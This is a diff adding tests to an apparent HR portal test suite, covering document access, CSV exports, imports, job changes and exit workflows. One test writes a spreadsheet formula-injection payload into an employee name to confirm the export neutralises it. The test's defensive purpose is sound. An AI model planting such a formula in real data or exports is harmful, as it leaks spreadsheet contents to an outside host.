@@ -97,7 +97,7 @@ def _run(app):
                      ("ta.it", "it_onboarding"), ("ta.fm", "factory_manager"), ("ta.fin", "finance_payroll"),
                      ("ta.pay", "payroll_maker"), ("ta.admin", "hr_admin"), ("ta.mgr", "normal_user"),
                      ("ta.e1", "normal_user"), ("ta.e2", "normal_user"), ("ta.plain", "normal_user"),
-                     ("ta.ta", "hr_ta_officer"), ("ta.hrself", "hr_personnel")):
+                     ("ta.ta", "hr_ta_officer"), ("ta.hrself", "hr_personnel"), ("ta.hrm2", "hr_manager")):
         c.execute("INSERT INTO users (username, password_hash, full_name, role, is_active, created_at) "
                   "VALUES (?, 'x', ?, ?, 1, '2026-01-01')", (un, un, role))
         uid[un] = one("SELECT id FROM users WHERE username=?", (un,))["id"]
@@ -212,6 +212,18 @@ def _run(app):
           and one("SELECT COUNT(*) AS n FROM audit_logs WHERE action='hrm_doc_download'")["n"] == 1)
     check("documents: a plain user cannot download it (IDOR)",
           plain.get(f"/hr/employees/{n1['id']}/docs/{docs[0]['id']}/file").status_code == 404)
+    adm_cli = client("ta.admin")
+    check("documents: the national ID scan needs hrm_sensitive_view (hr_admin refused)",
+          adm_cli.get(f"/hr/employees/{n1['id']}/docs/{docs[0]['id']}/file").status_code == 404
+          and not S.employee_file(U("ta.admin"), n1["id"])["docs"][0]["can_download"])
+    photo = next(d for d in docs if d["doc_type"] == "photos")
+    pers.post(f"/hr/employees/{n1['id']}/docs/{photo['id']}", data={
+        "_csrf": "tok", "status": "missing", "file": (io.BytesIO(b"%PDF-1.4 photo"), "صورة_شخصية.pdf", "application/pdf")},
+        content_type="multipart/form-data")
+    r = adm_cli.get(f"/hr/employees/{n1['id']}/docs/{photo['id']}/file")
+    check("documents: a non-sensitive scan with an Arabic file name downloads (RFC 5987, no-store)",
+          r.status_code == 200 and "no-store" in r.headers.get("Cache-Control", "")
+          and "filename*=" in r.headers.get("Content-Disposition", ""), (r.status_code, r.headers.get("Content-Disposition")))
     for d in docs[1:]:
         S.set_doc(n1["id"], d["id"], "received" if d["required"] else "waived", "demo note", None, U("ta.pers"))
     check("P2.1 documents complete -> IT account", act("ta.pers", "docs_check", inst)["ok"] and open_steps(inst) == ["it_account"])
@@ -219,14 +231,23 @@ def _run(app):
     check("P2.1 IT step needs a fingerprint / card", res.get("error") == "hrm.core.err.fingerprint_required", res)
     res = S.add_statutory(n1["id"], {"kind": "si", "number": "SI-DEMO-1"}, U("ta.pers"))
     check("P2.1 no SI registration before the Personnel Manager approves", res == "hrm.core.err.statutory_before_pm", res)
-    c.execute("UPDATE prob_employees SET fingerprint_id='FP-DEMO-1' WHERE id=?", (n1["id"],))
-    c.commit()
-    check("P2.1 IT done -> Personnel Manager approval", act("ta.it", "it_account", inst)["ok"] and open_steps(inst) == ["pm_approval"])
+    check("P2.1 IT cannot set the IDs of a file it has no step on", S.set_it_ids(emp["TA-3"], {"fingerprint_id": "FP-X"},
+                                                                                U("ta.it")) == "hrm.core.err.forbidden")
+    it = client("ta.it")
+    r = it.post(f"/hr/employees/{n1['id']}/it", data={"_csrf": "tok", "fingerprint_id": "FP-DEMO-1", "card_no": "CARD-DEMO-1"})
+    check("P2.1 IT records fingerprint + card on its own step (form on the file)",
+          one("SELECT fingerprint_id, card_no FROM prob_employees WHERE id=?", (n1["id"],)) ==
+          {"fingerprint_id": "FP-DEMO-1", "card_no": "CARD-DEMO-1"}, r.status_code)
+    check("P2.1 IT sees its form on the file page", "hrm.core.it.title" in it.get(f"/hr/employees/{n1['id']}").get_data(as_text=True))
+    res = act("ta.it", "it_account", inst)
+    check("P2.1 IT step needs a linked account (or 'no system account')", res.get("error") == "hrm.core.err.account_required", res)
+    check("P2.1 IT done -> Personnel Manager approval", act("ta.it", "it_account", inst, data={"no_account": True})["ok"]
+          and open_steps(inst) == ["pm_approval"])
     check("P2.1 HR personnel cannot take the PM decision", task("ta.pers", "pm_approval", inst) is None)
     check("P2.1 PM reject -> back to master data", act("ta.pm", "pm_approval", inst, "reject", "check job")["ok"]
           and open_steps(inst) == ["master_data"], open_steps(inst))
     for un, step in (("ta.pers", "master_data"), ("ta.pers", "docs_check"), ("ta.it", "it_account"), ("ta.pm", "pm_approval")):
-        act(un, step, inst)
+        act(un, step, inst, data={"no_account": True} if step == "it_account" else None)
     check("P2.1 PM approve -> SI / labour office registration", open_steps(inst) == ["social_insurance"], open_steps(inst))
     res = act("ta.pers", "social_insurance", inst)
     check("P2.1 activation needs SI and labour office registrations", res.get("error") == "hrm.core.err.statutory_required", res)
@@ -234,6 +255,11 @@ def _run(app):
     check("P2.1 one live registration per kind", S.add_statutory(n1["id"], {"kind": "si", "number": "SI-DEMO-2"}, U("ta.pers"))
           == "hrm.core.err.statutory_open")
     S.add_statutory(n1["id"], {"kind": "labour_office", "number": "LO-DEMO-1"}, U("ta.pers"))
+    r = client("ta.hrm").get("/hr/statutory/export.csv")
+    check("NOSI export: SI / labour-office registrations, gated + audited", r.status_code == 200
+          and "SI-DEMO-1" in r.get_data(as_text=True)
+          and "statutory" in one("SELECT detail FROM audit_logs WHERE action='hrm_data_export' ORDER BY id DESC LIMIT 1")["detail"])
+    check("NOSI export: refused without hrm_data_export", pers.get("/hr/statutory/export.csv").status_code == 403)
     check("P2.1 registration done -> File Activated", act("ta.pers", "social_insurance", inst)["ok"]
           and wf.state(inst)["status"] == "completed")
     n1 = one("SELECT * FROM prob_employees WHERE id=?", (n1["id"],))
@@ -292,6 +318,46 @@ def _run(app):
           and "hrm.core.me.not_linked" in plain.get("/hr/me/profile").get_data(as_text=True))
     r = e1.get("/hr/me/letter.pdf")
     check("self-service: employment certificate PDF", r.status_code == 200 and r.data[:4] == b"%PDF")
+    from app.hrm.core import letters
+    check("letters: gendered Arabic forms build", letters.employment_certificate(dict(S.get_employee(c, emp["TA-1"]), gender="f"))[:4]
+          == b"%PDF")
+    r = e1.get("/hr/me/salary-letter.pdf")
+    check("self-service: salary certificate PDF, amount withheld until HR policy allows",
+          r.status_code == 200 and r.data[:4] == b"%PDF"
+          and one("SELECT detail FROM audit_logs WHERE action='hrm_letter_salary' ORDER BY id DESC LIMIT 1")["detail"].endswith("amount=no"))
+    c.execute("UPDATE hrm_settings SET value='yes' WHERE key='letter_salary_amounts'")
+    c.commit()
+    e1.get("/hr/me/salary-letter.pdf")
+    check("self-service: salary certificate shows the basic once allowed",
+          one("SELECT detail FROM audit_logs WHERE action='hrm_letter_salary' ORDER BY id DESC LIMIT 1")["detail"].endswith("amount=yes"))
+    check("self-service: an unlinked user gets no salary letter", plain.get("/hr/me/salary-letter.pdf").status_code == 404)
+    check("birthdays: an unlinked account without HR rights sees none on /hr/me",
+          "hrm.core.me.birthdays" not in plain.get("/hr/me").get_data(as_text=True)
+          and "hrm.core.me.birthdays" in e1.get("/hr/me").get_data(as_text=True))
+    r = e1.get("/hr/me?easy=1")
+    html = e1.get("/hr/me").get_data(as_text=True)
+    check("Easy Mode: toggled per browser, big tiles, no side panels", r.status_code == 302 and "hra-easy" in html
+          and "hrm.core.me.birthdays" not in html and "hrm.core.me.easy_off" in html)
+    e1.get("/hr/me?easy=0")
+    check("queue: /hr/queue is the one HR inbox", hrm.get("/hr/queue").headers.get("Location", "").endswith("/hr/approvals"))
+    c.execute("UPDATE prob_employees SET file_status='pending_docs' WHERE id=?", (emp["TA-2"],))
+    S.ensure_docs(c, emp["TA-2"])
+    c.commit()
+    d2 = next(d for d in S.docs(c, emp["TA-2"]) if d["doc_type"] == "qualification")
+    e2c = client("ta.e2")
+    check("self upload: the employee page offers upload while documents are pending",
+          f"/hr/me/docs/{d2['id']}" in e2c.get("/hr/me/profile").get_data(as_text=True))
+    e2c.post(f"/hr/me/docs/{d2['id']}", data={"_csrf": "tok", "file": (io.BytesIO(b"%PDF-1.4 q"), "q.pdf", "application/pdf")},
+             content_type="multipart/form-data")
+    check("self upload: the new hire uploads their own missing paper (received)",
+          one("SELECT status FROM hrm_employee_docs WHERE id=?", (d2["id"],))["status"] == "received")
+    d1 = next(d for d in S.docs(c, emp["TA-2"]) if d["doc_type"] == "photos")
+    check("self upload: refused for someone else's document",
+          S.self_doc_upload(U("ta.e1"), d1["id"], None) == "hrm.core.err.forbidden")
+    c.execute("UPDATE prob_employees SET file_status=NULL WHERE id=?", (emp["TA-2"],))
+    c.commit()
+    check("self upload: refused once the file is no longer pending documents",
+          S.self_doc_upload(U("ta.e2"), d1["id"], None) == "hrm.core.err.forbidden")
     r = e1.get("/hr/directory?q=TA")
     html = r.get_data(as_text=True)
     check("directory: colleagues see work data, never birth date or national ID", r.status_code == 200
@@ -301,11 +367,16 @@ def _run(app):
     check("team page: the manager sees the report", "TA-1" in mgr.get("/hr/team").get_data(as_text=True))
     r = hrm.get("/hr/employees/export.csv")
     check("export: gated + audited", r.status_code == 200 and "TA-1" in r.get_data(as_text=True)
-          and one("SELECT COUNT(*) AS n FROM audit_logs WHERE action='hrm_data_export'")["n"] == 1)
+          and one("SELECT COUNT(*) AS n FROM audit_logs WHERE action='hrm_data_export' AND detail LIKE 'employees:%'")["n"] == 1)
     check("export: refused without hrm_data_export", pers.get("/hr/employees/export.csv").status_code == 403)
     check("export: national IDs masked unless sensitive", "29001011234567" in r.get_data(as_text=True))
     r = admin.get("/hr/employees/export.csv")
     check("export: hr_admin (no export grant) refused", r.status_code == 403)
+    c.execute("UPDATE prob_employees SET name_ar=? WHERE id=?", ('=HYPERLINK("http://x/?"&A1,"click")', emp["TA-3"]))
+    c.commit()
+    check("export: a formula in a cell is neutralised", "'=HYPERLINK" in hrm.get("/hr/employees/export.csv").get_data(as_text=True))
+    c.execute("UPDATE prob_employees SET name_ar=NULL WHERE id=?", (emp["TA-3"],))
+    c.commit()
     for path in ("/hr/employees", "/hr/employees/new", f"/hr/employees/{n1['id']}", "/hr/employees/quality",
                  "/hr/employees/links", "/hr/contracts", "/hr/import", "/hr/me", "/hr/me/requests", "/hr/directory",
                  "/hr/org", "/hr/changes", "/hr/exits", "/hr/exits/insights", "/hr/settings/lifecycle", "/hr/"):
@@ -314,7 +385,8 @@ def _run(app):
     for path in ("/hr/changes/new", "/hr/exits/new"):
         check(f"page renders for HR personnel (raises requests): {path}", pers.get(path).status_code == 200)
         check(f"the HR manager approves, does not raise: {path}", hrm.get(path).status_code == 403)
-    for tab in ("personal", "assignments", "contracts", "documents", "statutory", "bank", "time", "account", "history"):
+    for tab in ("personal", "assignments", "contracts", "documents", "statutory", "bank", "time", "account", "history",
+                "advances", "cases", "training"):
         check(f"employee tab renders: {tab}", hrm.get(f"/hr/employees/{n1['id']}?tab={tab}").status_code == 200)
     for path in ("/hr/settings/lifecycle", "/hr/import", "/hr/employees/links", "/hr/contracts", "/hr/exits/insights"):
         check(f"plain user refused: {path}", plain.get(path).status_code == 403, plain.get(path).status_code)
@@ -403,12 +475,40 @@ def _run(app):
     bt2, _ = imp.batch(bid2)
     check("import: the same file again changes nothing except salary (idempotent)", bt2["creates"] == 0
           and bt2["updates"] == 1 and bt2["with_salary"], bt2)
-    imp.apply(bid2, U("ta.hrm"))
+    check("import: a batch with salaries is applied by a second person", imp.apply(bid2, U("ta.hrm"))[1]
+          == "hrm.core.imp.err_four_eyes")
+    imp.apply(bid2, U("ta.hrm2"))
     check("import: salary as Decimal text", k.salary_on(c, ti1["id"], "2026-03-01")["basic"]["amount"] == Decimal("4200.50"))
     up = FileStorage(io.BytesIO(csv_bytes), filename="demo.csv", content_type="text/csv")
     bid3, _ = imp.stage(up, U("ta.hrm"), "2026-02-01")
     check("import: third run is all unchanged", imp.batch(bid3)[0]["updates"] == 0)
     check("import pages render", hrm.get(f"/hr/import/{bid}").status_code == 200)
+    check("import: 'Brüt' (gross) is not read as the basic", imp.map_header([["Sicil No", "Ad Soyad", "Brüt"]])[1]
+          == {0: "employee_code", 1: "employee_name"})
+
+    def stage_rows(un, body):
+        b, e = imp.stage(FileStorage(io.BytesIO(("employee_code,employee_name,status,national_id\n" + body).encode()),
+                                     filename="x.csv", content_type="text/csv"), U(un))
+        return {r["employee_code"]: r["error"] for r in imp.batch(b)[1]}
+    errs = stage_rows("ta.pers", "TA-3,Demo TA-3,suspended,\nTA-2,Demo TA-2,resigned,\nTA-HRX,Demo New X,exited,\n"
+                                 "TA-NX,Demo Dup,active,29001011234567\n")
+    check("import: an unknown status word is an error, never 'active'", errs.get("TA-3") == "hrm.core.imp.err_status", errs)
+    check("import: 'resigned' on a live employee must go through P2.5", errs.get("TA-2") == "hrm.core.imp.err_use_exit", errs)
+    check("import: a new 'exited' row is refused too", errs.get("TA-HRX") == "hrm.core.imp.err_use_exit", errs)
+    check("import: a national ID already on another employee is refused", errs.get("TA-NX") == "hrm.core.err.nid_duplicate", errs)
+    errs = stage_rows("ta.hrself", "TA-HR,Demo Self,active,\n")
+    check("import: the uploader's own record is an error row", errs.get("TA-HR") == "hrm.core.imp.err_self", errs)
+    scoped = dict(U("ta.pers"), scope_department="Demo Cutting")
+    b, _ = imp.stage(FileStorage(io.BytesIO(b"employee_code,employee_name\nTA-2,Demo Moved\n"), filename="s.csv",
+                                 content_type="text/csv"), scoped)
+    check("import: an employee outside the uploader's department scope is an error row",
+          imp.batch(b)[1][0]["error"] == "hrm.core.imp.err_scope")
+    c.execute("UPDATE prob_employees SET employment_status='exited' WHERE id=?", (emp["TA-3"],))
+    c.commit()
+    errs = stage_rows("ta.pers", "TA-3,Demo TA-3,active,\n")
+    check("import: an employee exited in the portal is never reactivated", errs.get("TA-3") == "hrm.core.imp.err_exited", errs)
+    c.execute("UPDATE prob_employees SET employment_status='active' WHERE id=?", (emp["TA-3"],))
+    c.commit()
     # TA-1 moved department by import; put it back for the change tests
     c.execute("UPDATE prob_employees SET dept_id=?, section_id=? WHERE id=?", (org["D1"], org["S1"], emp["TA-1"]))
     c.commit()
@@ -453,7 +553,23 @@ def _run(app):
     check("P2.4 Arabic change letter PDF (numbered)", letter and letter.startswith("JC-") and r.status_code == 200
           and r.data[:4] == b"%PDF")
     check("P2.4 the subject employee cannot read the change record", e1.get(f"/hr/changes/{cid}").status_code == 404)
+    r = e1.get(f"/hr/changes/{cid}/letter.pdf")
+    check("P2.4 ...but downloads their own letter once it is decided", r.status_code == 200 and r.data[:4] == b"%PDF")
+    check("P2.4 a colleague cannot download it", client("ta.e2").get(f"/hr/changes/{cid}/letter.pdf").status_code == 404)
     check("P2.4 a plain user cannot read it", plain.get(f"/hr/changes/{cid}").status_code == 404)
+    above = wf.CONDITIONS["above_threshold"]
+    ex = CH._pct(Decimal("2000.00"), Decimal("2200.08"), exact=True)
+    check("P2.4 10.004% is above a 10% threshold (decided unrounded; shown as 10.00)",
+          above({"kind": "salary", "change_pct": str(ex)}, {"p24_fm_threshold_pct": "10"})
+          and str(CH._pct(Decimal("2000.00"), Decimal("2200.08"))) == "10.00")
+    check("P2.4 exactly 10% stops at the HR Manager", not above({"kind": "salary", "change_pct": "10.000"},
+                                                                {"p24_fm_threshold_pct": "10"}))
+    check("P2.4 a pay cut beyond the threshold goes to the Factory Manager",
+          above({"kind": "salary", "change_pct": "-40.00"}, {"p24_fm_threshold_pct": "10"}))
+    scoped = dict(U("ta.pers"), scope_department="Demo Cutting")
+    check("P2.4 a department-scoped HR user cannot raise a change outside the scope",
+          not CH.can_request(scoped, S.get_employee(c, emp["TA-2"]), c))
+    check("P2.4 ...nor list one", all(x["employee_id"] != emp["TA-2"] for x in CH.listing(scoped, {})))
     # raise above the threshold (10%) -> factory manager
     th = Decimal(wf._settings().get("p24_fm_threshold_pct") or "10")
     check("P2.4 HR personnel without amounts access cannot type an amount",
@@ -506,15 +622,35 @@ def _run(app):
         S.today = real_today
     check("P2.4 on the effective date the master moves (apply_due, idempotent)", n == 1 and CH.apply_due(c) == 0
           and one("SELECT job_id FROM prob_employees WHERE id=?", (emp["TA-3"],))["job_id"] == org["J2"])
+    # the subject never acts on their own change, task steps included
+    cs, _ = CH.create(U("ta.pers"), {"employee_id": emp["TA-HR"], "kind": "transfer", "dept_id": org["D1"],
+                                     "effective_date": today.isoformat(), "reason": "demo"})
+    i5 = one("SELECT wf_instance_id FROM hrm_changes WHERE id=?", (cs,))["wf_instance_id"]
+    c.execute("UPDATE hrm_wf_tasks SET assignee_user_id=?, assignee_role=NULL WHERE instance_id=? AND status='open'",
+              (uid["ta.pm"], i5))
+    c.commit()
+    act("ta.pm", "eligibility", i5)
+    act("ta.hrm", "hr_manager", i5)
+    res = act("ta.hrself", "update_record", i5)
+    check("P2.4 the employee cannot do 'update record' on their own change", res.get("error") == "hrm.chg.err.self", res)
+    act("ta.pers", "update_record", i5)
+    sw = S.lifecycle_sweep()
+    check("P2.4 the background pass applies due changes + contract sweep", set(sw) == {"changes_applied",
+                                                                                     "contracts_expired", "reminded"}, sw)
     for p in ("/hr/changes", f"/hr/changes/{cid}", f"/hr/changes/new?employee_id={emp['TA-2']}"):
         check(f"P2.4 page renders: {p}", pers.get(p).status_code == 200, pers.get(p).status_code)
     check("P2.4 a manager's new-change page lists only the team", "TA-3" not in mgr.get("/hr/changes/new").get_data(as_text=True))
 
     # ===================== 9. P2.5 end of service =========================================
     check("P2.5 an employee resigns only for themselves", X.create(U("ta.e1"), {"employee_id": emp["TA-3"], "kind": "termination",
+                                                                                "notice_date": "2020-01-01",
                                                                                 "lwd": today.isoformat()}, self_service=True)[0]
           is not None and one("SELECT employee_id, kind FROM hrm_exits ORDER BY id DESC LIMIT 1") ==
           {"employee_id": emp["TA-1"], "kind": "resignation"})
+    check("P2.5 self-service: the notice date is today, never a backdated form value",
+          one("SELECT notice_date FROM hrm_exits ORDER BY id DESC LIMIT 1")["notice_date"] == today.isoformat())
+    check("P2.5 self-service form hides the notice date", 'name="notice_date"' not in
+          client("ta.e2").get("/hr/me/exit").get_data(as_text=True))
     xid = one("SELECT id FROM hrm_exits ORDER BY id DESC LIMIT 1")["id"]
     check("P2.5 one open exit per employee", X.create(U("ta.pers"), {"employee_id": emp["TA-1"], "kind": "termination",
                                                                      "lwd": today.isoformat()})[1] == "hrm.exit.err.open")
@@ -526,6 +662,18 @@ def _run(app):
     check("P2.5 reference + five clearance items", x["reference"].startswith("EX-")
           and one("SELECT COUNT(*) AS n FROM hrm_clearance_items WHERE exit_id=?", (xid,))["n"] == 5)
     check("P2.5 starts with the direct manager confirming the last day", task("ta.mgr", "confirm_lwd", ix) is not None)
+    html = mgr.get(f"/hr/exits/{xid}").get_data(as_text=True)
+    check("P2.5 the manager can move the last day on the confirm step; no dead 'Send back' button",
+          "hrm.exit.lwd_change" in html and 'value="reject"' not in html)
+    check("P2.5 the last day cannot be before the notice date", X.set_lwd(U("ta.mgr"), xid, "2020-01-01")
+          == "hrm.exit.err.lwd_before_notice")
+    check("P2.5 only the confirming manager moves it", X.set_lwd(U("ta.pers"), xid, today.isoformat()) == "hrm.exit.err.forbidden")
+    check("P2.5 the manager moves it", X.set_lwd(U("ta.mgr"), xid, today.isoformat()) is None)
+    scoped = dict(U("ta.pers"), scope_department="Demo Sewing")
+    check("P2.5 a department-scoped HR user does not see exits outside the scope",
+          all(x["id"] != xid for x in X.listing(scoped, {})) and X.detail(scoped, xid) is None)
+    c.execute("UPDATE prob_employees SET fingerprint_id='FP-DEMO-T1' WHERE id=?", (emp["TA-1"],))
+    c.commit()
     act("ta.mgr", "confirm_lwd", ix)
     check("P2.5 clearance (notice served? no) -> five departments in parallel",
           act("ta.pers", "clearance", ix, data={"notice_served": False})["ok"]
@@ -546,19 +694,34 @@ def _run(app):
     act("ta.fin", "notice_deduction", ix)
     act("ta.fin", "settlement", ix)
     check("P2.5 settlement stored on the exit", one("SELECT settlement_json FROM hrm_exits WHERE id=?", (xid,))["settlement_json"])
+    check("P2.5 withdrawing is HR's act (Finance refused)", X.cancel(U("ta.fin"), xid, "x") == "hrm.exit.err.forbidden")
     act("ta.pers", "assets_access", ix)
     xr = one("SELECT * FROM hrm_exits WHERE id=?", (xid,))
-    check("P2.5 access revoked (fingerprint, card, SI cancelled) recorded", xr["revoked_json"] and '"by": "ta.pers"' in xr["revoked_json"])
+    check("P2.5 access revoked (fingerprint, card, SI cancelled) recorded", xr["revoked_json"] and '"by": "ta.pers"' in xr["revoked_json"]
+          and '"fingerprint": true' in xr["revoked_json"])
+    check("P2.5 no withdrawal once access is revoked", X.cancel(U("ta.pers"), xid, "taken back") == "hrm.exit.err.revoked")
+    html = pers.get(f"/hr/exits/{xid}").get_data(as_text=True)
+    check("P2.5 the revoked panel is rendered, translated (no raw True/False)", "hrm.exit.rv.removed" in html
+          and ">True<" not in html)
     check("P2.5 HR manager reject -> back to settlement", act("ta.hrm", "hr_manager", ix, "reject", "recheck")["ok"]
           and open_steps(ix) == ["settlement"])
     act("ta.fin", "settlement", ix)
     act("ta.pers", "assets_access", ix)
+    check("P2.5 a second pass keeps what was really revoked", '"fingerprint": true' in
+          one("SELECT revoked_json FROM hrm_exits WHERE id=?", (xid,))["revoked_json"])
     check("P2.5 HR manager approve -> final payment", act("ta.hrm", "hr_manager", ix)["ok"] and open_steps(ix) == ["final_payment"]
           and one("SELECT status FROM hrm_exits WHERE id=?", (xid,))["status"] == "approved")
     r = e1.get(f"/hr/exits/{xid}")
     check("P2.5 the employee follows their exit but never sees the settlement", r.status_code == 200
           and "hrm.exit.settlement" not in r.get_data(as_text=True))
     check("P2.5 a colleague cannot open it (IDOR)", client("ta.e2").get(f"/hr/exits/{xid}").status_code == 404)
+    check("P2.5 Payroll sees the worksheet on its final-payment step", "hrm.exit.settlement" in
+          client("ta.pay").get(f"/hr/exits/{xid}").get_data(as_text=True))
+    k.leave_entry(c, emp["TA-1"], "annual", "accrual", Decimal("1.75"), "2026-02-01", by="test")   # after approval
+    c.commit()
+    fut_ch, _ = mk("ta.mgr", employee_id=emp["TA-1"], kind="transfer", dept_id=org["D1"], section_id=org["S1"],
+                   effective_date=(today + timedelta(days=20)).isoformat())
+    c.commit()
     check("P2.5 final payment -> Exit Completed", act("ta.pay", "final_payment", ix)["ok"] and wf.state(ix)["status"] == "completed")
     e1row = one("SELECT * FROM prob_employees WHERE id=?", (emp["TA-1"],))
     check("P2.5 completion: exited, inactive, exit date", e1row["employment_status"] == "exited" and e1row["active"] == 0
@@ -566,21 +729,37 @@ def _run(app):
     check("P2.5 completion: assignments and salaries closed on the last day",
           one("SELECT COUNT(*) AS n FROM hrm_assignments WHERE employee_id=? AND valid_to IS NULL", (emp["TA-1"],))["n"] == 0
           and one("SELECT COUNT(*) AS n FROM hrm_salaries WHERE employee_id=? AND valid_to IS NULL", (emp["TA-1"],))["n"] == 0)
-    check("P2.5 completion: leave balance paid out in the ledger", k.leave_balance(c, emp["TA-1"], "annual", today) == 0
-          and one("SELECT COUNT(*) AS n FROM hrm_leave_ledger WHERE employee_id=? AND entry_kind='payout'", (emp["TA-1"],))["n"] == 1)
+    pay = one("SELECT days FROM hrm_leave_ledger WHERE employee_id=? AND entry_kind='payout'", (emp["TA-1"],))
+    check("P2.5 completion: the payout is the approved worksheet's days (12.5), not a fresh balance",
+          pay and Decimal(pay["days"]) == Decimal("-12.5"), pay)
+    check("P2.5 completion: an open job change is cancelled with the exit",
+          one("SELECT status FROM hrm_changes WHERE id=?", (fut_ch,))["status"] == "cancelled")
     check("P2.5 completion: the account is deactivated and its sessions ended", U("ta.e1")["is_active"] == 0
           and (U("ta.e1")["session_epoch"] or 0) >= 1)
     check("P2.5 completion: live contract ended", all(x["status"] != "active" for x in S.contracts_of(c, emp["TA-1"])))
     # notice served path + lwd in the future veto + confirmed notice rule
     c.execute("UPDATE hrm_settings SET value='30' WHERE key='p25_notice_days'")
-    c.execute("UPDATE hrm_settings SET value='confirmed' WHERE key='p25_rules_status'")
     c.commit()
     fut = (today + timedelta(days=12)).isoformat()
     xid2, err = X.create(U("ta.pers"), {"employee_id": emp["TA-2"], "kind": "resignation", "notice_date": today.isoformat(),
                                         "lwd": fut})
     x2 = one("SELECT * FROM hrm_exits WHERE id=?", (xid2,))
     ni = X.notice_info(x2)
+    check("P2.5 a typed but unconfirmed notice rule drives nothing (BLOCKED)", ni["required"] is None and ni["short"] is None, ni)
+    c.execute("UPDATE hrm_settings SET value='confirmed' WHERE key='p25_rules_status'")
+    c.execute("UPDATE hrm_settings SET value=? WHERE key='p25_notice_effective_from'", ((today + timedelta(days=1)).isoformat(),))
+    c.commit()
+    check("P2.5 a rule not yet in force on the notice date drives nothing", X.notice_info(x2)["short"] is None)
+    c.execute("UPDATE hrm_settings SET value='' WHERE key='p25_notice_effective_from'")
+    c.commit()
+    ni = X.notice_info(x2)
     check("P2.5 notice short = rule 30 - given 12 = 18 days (once confirmed)", ni["given"] == 12 and ni["short"] == 18, ni)
+    check("P2.5 Personnel's 'notice served' tick wins over the dates (short 0)",
+          X.notice_info(dict(x2, notice_served=1))["short"] == 0
+          and next(l for l in X.settlement(c, dict(x2, notice_served=1))["lines"] if l["code"] == "notice_deduction")["days"] == "0")
+    nns = wf.CONDITIONS["not_notice_served"]
+    check("P2.5 no notice-deduction step for an employer-side exit", not nns({"kind": "termination"}, {})
+          and nns({"kind": "resignation"}, {}) and not nns({"kind": "resignation", "notice_served": True}, {}))
     ix2 = x2["wf_instance_id"]
     act("ta.mgr", "confirm_lwd", ix2)
     act("ta.pers", "clearance", ix2, data={"notice_served": True})
@@ -588,8 +767,21 @@ def _run(app):
                      ("ta.pers", "clr_hr")):
         act(un, step, ix2)
     check("P2.5 notice served -> no notice deduction step", open_steps(ix2) == ["settlement"], open_steps(ix2))
-    act("ta.fin", "settlement", ix2)
-    act("ta.pers", "assets_access", ix2)
+    res = act("ta.fin", "settlement", ix2)
+    check("P2.5 the settlement waits for the last working day", res.get("error") == "hrm.exit.err.settle_before_lwd", res)
+    real_today = S.today
+    S.today = lambda: real_today() + timedelta(days=12)
+    try:
+        act("ta.fin", "settlement", ix2)
+    finally:
+        S.today = real_today
+    res = act("ta.pers", "assets_access", ix2)
+    check("P2.5 access is not revoked before the last working day", res.get("error") == "hrm.exit.err.lwd_future", res)
+    S.today = lambda: real_today() + timedelta(days=12)
+    try:
+        act("ta.pers", "assets_access", ix2)
+    finally:
+        S.today = real_today
     act("ta.hrm", "hr_manager", ix2)
     res = act("ta.pay", "final_payment", ix2)
     check("P2.5 final payment is refused before the last working day", res.get("error") == "hrm.exit.err.lwd_future", res)
@@ -606,6 +798,17 @@ def _run(app):
     c.rollback()
     check("P2.5 HR can withdraw an exit with a reason", X.cancel(U("ta.pers"), xid3, "") == "hrm.exit.err.reason"
           and X.cancel(U("ta.pers"), xid3, "taken back") is None and wf.state(ix3)["status"] == "cancelled")
+    # segregation of duties on task steps: an HR officer never clears their own exit
+    xid4, _ = X.create(U("ta.pers"), {"employee_id": emp["TA-HR"], "kind": "termination", "lwd": today.isoformat()})
+    ix4 = one("SELECT wf_instance_id FROM hrm_exits WHERE id=?", (xid4,))["wf_instance_id"]
+    c.execute("UPDATE hrm_wf_tasks SET assignee_user_id=NULL, assignee_role='hr_personnel' WHERE instance_id=? "
+              "AND status='open'", (ix4,))       # TA-HR has no manager: put the first step on a role
+    c.commit()
+    res = act("ta.hrself", "confirm_lwd", ix4)
+    check("P2.5 the leaver cannot act on any step of their own exit", res.get("error") == "hrm.exit.err.self", res)
+    html = client("ta.hrself").get(f"/hr/exits/{xid4}").get_data(as_text=True)
+    check("P2.5 an HR leaver never sees their own settlement", "hrm.exit.settlement" not in html)
+    X.cancel(U("ta.pers"), xid4, "demo")
     # exit interview + insights (confidential)
     check("P2.5 exit interview needs sensitive access", X.save_interview(U("ta.admin"), xid, {"reason_code": "exit_career"})
           == "hrm.exit.err.forbidden")
@@ -629,6 +832,14 @@ def _run(app):
                                              "confirm": "1"})
     check("rules: confirming is named and dated", wf._settings()["p25_rules_status"] == "confirmed"
           and "ta.hrm" in wf._settings()["p25_rules_confirmed_by"])
+    hrm.post("/hr/settings/lifecycle", data={"_csrf": "tok", "p24_fm_threshold_pct": "12.5", "p25_notice_days": "45",
+                                             "p25_notice_effective_from": "2027-01-01", "contract_reminder_days": "45"})
+    check("rules: editing only the effective date puts the rule back to BLOCKED", wf._settings()["p25_rules_status"] == "blocked")
+    r = hrm.get("/reporting/hrm_core_headcount")
+    check("reports: HR headcount report in the shared hub", r.status_code == 200, r.status_code)
+    for key in ("hrm_core_contracts", "hrm_core_exits"):
+        check(f"reports: {key} renders", hrm.get(f"/reporting/{key}").status_code == 200)
+    check("reports: refused without HR management", pers.get("/reporting/hrm_core_headcount").status_code in (403, 404))
     r = hrm.get("/search?q=TA-2")
     check("search: HR finds employees", r.status_code == 200 and any(x["type"] == "employee" for x in r.get_json()["results"]))
     r = plain.get("/search?q=TA-2")
